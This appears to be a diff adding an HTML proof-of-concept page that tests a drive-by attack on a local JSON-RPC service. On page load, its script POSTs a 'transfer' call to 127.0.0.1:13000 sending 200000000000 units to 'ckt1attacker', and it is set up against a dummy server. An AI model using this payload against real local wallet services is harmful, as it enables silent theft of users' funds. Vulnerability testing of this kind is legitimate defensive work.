@@ -1,0 +1,9 @@
+<!doctype html><meta charset="utf-8"><title>N1 dummy drive-by test</title>
+<script>
+// Serve this page from a PUBLIC https origin, run dummy server on 127.0.0.1:13000,
+// then open page. Watch dummy server log for TRANSFER_CALLED and browser prompt/console.
+fetch('http://127.0.0.1:13000/', {method:'POST', headers:{'Content-Type':'application/json'},
+ body: JSON.stringify({jsonrpc:'2.0',id:2,method:'transfer',params:[{capacity:200000000000,fee_rate:1000,to_address:'ckt1attacker'}]})})
+ .then(r=>r.text()).then(t=>document.body.textContent='RESP '+t)
+ .catch(e=>document.body.textContent='ERR '+e);
+</script>
